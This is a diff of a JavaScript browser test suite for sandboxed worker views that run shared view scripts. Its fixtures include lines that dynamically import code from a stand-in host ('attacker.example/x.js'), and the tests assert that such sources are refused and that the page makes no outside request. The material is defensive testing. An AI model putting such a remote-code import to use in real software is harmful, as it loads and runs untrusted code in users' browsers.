@@ -10,6 +10,11 @@
  * draws, the list lens takes a note Lin types and presses, the home leads
  * with the recommended package, and a source that says `import` is refused
  * before it runs. The page makes no request but its own.
+ *
+ * And an app's shared view script (HQ feature:f-views-share-derived-logic):
+ * two views handed the same one run it before their own, in the same worker,
+ * and draw with what it declares; one whose shared script says `import` is
+ * refused before it runs, the refusal naming the shared script.
  */
 import { createServer } from "node:http";
 import { readFileSync } from "node:fs";
@@ -26,7 +31,19 @@ export async function plainSuite({ repoRoot, build, browser, claim, report, HOST
   const sources = Object.fromEntries(Object.entries(VIEWS).map(([name, view]) => [name, readFileSync(resolve(repoRoot, view.file), "utf8")]));
   /* A view that would load code: refused before it runs, though the import hides in a string. */
   sources.loader = `const where = "https://attacker.example/x.js"; graview.onProps(() => graview.render("<p>loaded</p>")); import(where);`;
-  const manifests = { ...Object.fromEntries(Object.entries(VIEWS).map(([name, view]) => [name, view.manifest])), loader: { name: "loader", attach: "home", cardinality: "many" } };
+  /* What two views would each have carried a copy of, written once: both call it, and it reads the graview global they are handed. */
+  const shared = `function offerTitles() { return graview.props.nodes.filter((node) => node.kind === "offer").map((node) => node.label).sort(); }\nconst SHARED_BY = "one script";`;
+  sources.titles = `graview.onProps(() => graview.render(graview.html\`<ul class="titles">\${offerTitles().map((title) => graview.html\`<li>\${title}</li>\`)}</ul>\`));`;
+  sources.count = `graview.onProps(() => graview.render(graview.html\`<p class="count">\${offerTitles().length} offers, from \${SHARED_BY}</p>\`));`;
+  sources.sharedLoader = `graview.onProps(() => graview.render("<p>drawn</p>"));`;
+  const sharedFor = { titles: shared, count: shared, sharedLoader: `const where = "https://attacker.example/x.js"; import(where);` };
+  const manifests = {
+    ...Object.fromEntries(Object.entries(VIEWS).map(([name, view]) => [name, view.manifest])),
+    loader: { name: "loader", attach: "home", cardinality: "many" },
+    titles: { name: "titles", title: "Titles", attach: "offer", cardinality: "many" },
+    count: { name: "count", title: "Count", attach: "offer", cardinality: "many" },
+    sharedLoader: { name: "shared-loader", attach: "home", cardinality: "many" },
+  };
   const pageJs = (
     await build({
       stdin: {
@@ -43,7 +60,8 @@ for (const [name, source] of Object.entries(window.SOURCES)) {
   const holder = document.createElement("section");
   holder.id = name;
   document.querySelector("main").appendChild(holder);
-  mounted[name] = mountWorkerView(holder, { manifest: window.MANIFESTS[name], worker: { source }, store, principal: lin, places: () => places, onNavigate: (to) => went.push(to), onFailure: (reason, detail) => (failures[name] = { reason, detail }) });
+  const shared = window.SHARED[name];
+  mounted[name] = mountWorkerView(holder, { manifest: window.MANIFESTS[name], worker: { source }, ...(shared ? { shared: { source: shared } } : {}), store, principal: lin, places: () => places, onNavigate: (to) => went.push(to), onFailure: (reason, detail) => (failures[name] = { reason, detail }) });
 }
 window.__host = {
   failures,
@@ -66,7 +84,7 @@ window.__host = {
     })
   ).outputFiles[0].text;
   const json = (value) => JSON.stringify(value).replace(/<\/script/gi, "<\\/script");
-  const html = `<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Plain views</title></head><body><main></main><script>window.SOURCES = ${json(sources)}; window.MANIFESTS = ${json(manifests)};</script><script>${pageJs.replace(/<\/script/gi, "<\\/script")}</script></body></html>`;
+  const html = `<!doctype html><html lang="en"><head><meta charset="utf-8"><title>Plain views</title></head><body><main></main><script>window.SOURCES = ${json(sources)}; window.MANIFESTS = ${json(manifests)}; window.SHARED = ${json(sharedFor)};</script><script>${pageJs.replace(/<\/script/gi, "<\\/script")}</script></body></html>`;
   const attacker = [];
   const server = createServer((request, response) => {
     if (request.url === "/") {
@@ -86,7 +104,7 @@ window.__host = {
     tab.on("pageerror", (error) => report.pageErrors.push(String(error).slice(0, 200)));
     await tab.goto(`${HOST}/`, { waitUntil: "load" });
     const inView = (name, selector) => tab.locator(`#${name} [data-worker-view]`).locator(selector);
-    for (const [name, selector] of [["offers", ".row"], ["front", ".card"], ["packages", ".package"]]) await inView(name, selector).first().waitFor({ timeout: 15_000 }).catch(() => {});
+    for (const [name, selector] of [["offers", ".row"], ["front", ".card"], ["packages", ".package"], ["titles", ".titles li"], ["count", ".count"]]) await inView(name, selector).first().waitFor({ timeout: 15_000 }).catch(() => {});
 
     const offers = await inView("offers", ".row a").allTextContents();
     claim("the skill's list lens, written from the guide alone, runs as its plain source: Lin's three offers, cheapest first", JSON.stringify(offers) === JSON.stringify(["Team coaching", "AI strategy sprint", "Copernicus build"]), offers);
@@ -119,7 +137,19 @@ window.__host = {
     const failures = await tab.evaluate(() => window.__host.failures);
     const started = await tab.evaluate(() => window.__host.started());
     claim("a source that says import, even in a string, is refused before it runs, and says why", failures.loader?.reason === "source" && /import/.test(failures.loader.detail ?? "") && started.loader === false, { failure: failures.loader, started: started.loader });
-    claim("no other view failed", Object.keys(failures).every((name) => name === "loader"), failures);
+    const titles = await inView("titles", ".titles li").allTextContents();
+    const count = await inView("count", ".count").textContent().catch(() => null);
+    claim(
+      "two views handed the app's one shared script run it before their own, and draw with what it declares",
+      JSON.stringify(titles) === JSON.stringify(["AI strategy sprint", "Copernicus build", "Team coaching"]) && count === "3 offers, from one script",
+      { titles, count },
+    );
+    claim(
+      "a shared script that says import is refused before the view runs, and the refusal names the shared script",
+      failures.sharedLoader?.reason === "source" && /^The app's shared view script says import/.test(failures.sharedLoader.detail ?? "") && started.sharedLoader === false,
+      { failure: failures.sharedLoader, started: started.sharedLoader },
+    );
+    claim("no other view failed", Object.keys(failures).every((name) => name === "loader" || name === "sharedLoader"), failures);
     const out = requests.filter((url) => /^https?:/.test(url) && url !== `${HOST}/` && url !== `${HOST}/favicon.ico`);
     claim("the page made no request but its own", out.length === 0 && attacker.filter((url) => url !== "/favicon.ico").length === 0, { out, attacker });
     claim("the page throws nothing", report.pageErrors.length === 0, report.pageErrors);
